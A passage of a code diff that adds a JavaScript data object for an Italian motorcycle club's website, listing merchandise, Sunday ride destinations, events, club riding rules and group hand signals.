+      descrizione: "Interventi tecnici, manutenzione ordinaria e straordinaria e personalizzazioni per motociclisti.",
+      link: "",
+      logoUrl: "",
+      fotoUrl: ""
+    }
+  ],
+
+  mercatinoDefault: [],
+
+  merchandising: [
+    {
+      nome: "Maglia Ufficiale Fuori Giri Bikers",
+      prezzo: "€16",
+      descrizione: "T-Shirt ufficiale del club Fuori Giri Bikers: indossala alle uscite e sblocca subito il grado Rider Maglia e gli sconti presso tutti i Partner.",
+      taglie: ["S", "M", "L", "XL", "XXL"]
+    }
+  ],
+
+  meteDomenicaDefault: [
+    {
+      id: "meta_faito",
+      nome: "Monte Faito · Tornanti & Panorama",
+      ritrovo: "Orario e puntello comunicati nel gruppo membri",
+      dettagli: "Salita guidata tra curve e vista sul Golfo con sosta caffè in vetta.",
+      mapsUrl: "https://www.google.com/maps/search/?api=1&query=Monte+Faito",
+      attivaSondaggio: true
+    },
+    {
+      id: "meta_forcadacero",
+      nome: "Forca d'Acero · Tour Montagna",
+      ritrovo: "Orario e puntello comunicati nel gruppo membri",
+      dettagli: "Itinerario classico di montagna tra passi appenninici, curve ampie e sosta pranzo.",
+      mapsUrl: "https://www.google.com/maps/search/?api=1&query=Forca+d%27Acero",
+      attivaSondaggio: true
+    },
+    {
+      id: "meta_terminio",
+      nome: "Monte Terminio & Altopiano",
+      ritrovo: "Orario e puntello comunicati nel gruppo membri",
+      dettagli: "Percorso misto tra boschi e tornanti irpini con pausa ristoro di gruppo.",
+      mapsUrl: "https://www.google.com/maps/search/?api=1&query=Monte+Terminio",
+      attivaSondaggio: true
+    },
+    {
+      id: "meta_sperlonga",
+      nome: "Litorale & Sperlonga",
+      ritrovo: "Orario e puntello comunicati nel gruppo membri",
+      dettagli: "Giro scorrevole verso la costa laziale con sosta panoramica sul mare.",
+      mapsUrl: "https://www.google.com/maps/search/?api=1&query=Sperlonga",
+      attivaSondaggio: true
+    }
+  ],
+
+  votiDomenica: {},
+  votiPerUtente: {},
+
+  eventiFuturi: [
+    {
+      titolo: "Uscita Ufficiale Domenicale F.G.B.",
+      data: "Prossima Domenica",
+      luogo: "Dettagli nel gruppo WhatsApp Membri",
+      descrizione: "Partenza puntuale con pieno fatto e gomme in ordine. La meta finale segue l'esito del sondaggio."
+    }
+  ],
+
+  eventiPassati: [
+    {
+      titolo: "Motoraduno & Evento Multi-Club BKLF Academy",
+      data: "7 Giugno 2026",
+      luogo: "BKLF Academy",
+      descrizione: "Giornata di motori, community, contest, stand partner e passione condivisa su due e quattro ruote.",
+      racconto: "Un raduno memorabile organizzato insieme a tanti club e appassionati: esposizioni, contest, musica e grande partecipazione della family Fuori Giri Bikers.",
+      fotoUrl: ""
+    }
+  ],
+
+  notizieMotorsport: [
+    {
+      titolo: "Paddock Live · Aggiornamenti MotoGP & SBK",
+      categoria: "Motorsport",
+      fonteNome: "Paddock F.G.B.",
+      urlEsterno: "https://www.motogp.com",
+      riassunto: "Tutte le novità dai weekend di gara, classifiche e approfondimenti tecnici dal mondo delle due ruote.",
+      contenuto: "Segui qui le principali notizie e i link ufficiali del motorsport per restare aggiornato su piste, piloti e regolamenti.",
+      data: "2026"
+    }
+  ],
+
+  fotografiVerificati: [],
+  galleryMomenti: [],
+  proposteGiri: [],
+
+  regolamento: [
+    {
+      titolo: "1. Disciplina di Marcia & Sicurezza",
+      punti: [
+        "Si viaggia sempre con luci accese, abbigliamento tecnico adeguato e rispetto del Codice della Strada.",
+        "Vietati sorpassi azzardati all'interno del gruppo o manovre pericolose vicino ad altri rider.",
+        "Chi chiude il gruppo mantiene la posizione e segnala eventuali rallentamenti o imprevisti."
+      ]
+    },
+    {
+      titolo: "2. Puntelli, Pieno & Organizzazione",
+      punti: [
+        "Presentarsi alla partenza con serbatoio pieno e moto in regola con revisione e assicurazione.",
+        "Votare tempestivamente il sondaggio della domenica aiuta la Direzione Gara a definire orari e soste."
+      ]
+    },
+    {
+      titolo: "3. Gradi, Convenzioni & Spirito di Club",
+      punti: [
+        "Il rispetto reciproco viene prima di tutto: dentro e fuori dalla sella rappresenti Fuori Giri Bikers.",
+        "La Maglia Ufficiale F.G.B. sblocca il grado Rider Maglia; la partecipazione attiva porta allo Status FUORIGIRI 6+."
+      ]
+    }
+  ],
+
+  segnaliGruppo: [
+    { segnale: "Gamba o braccio teso verso il basso", significato: "Buca, ghiaia, sporco o ostacolo sull'asfalto sul lato indicato." },
+    { segnale: "Mano alzata con palmo aperto", significato: "Rallentare gradualmente o prepararsi a una sosta/svolta." },
+    { segnale: "Due dita verso il basso", significato: "Fila indiana / andatura ordinata per traffico o tratti stretti." },
+    { segnale: "Lampeggio o cenno verso il serbatoio", significato: "Necessità di rifornimento carburante alla prossima area." }
+  ]
+};
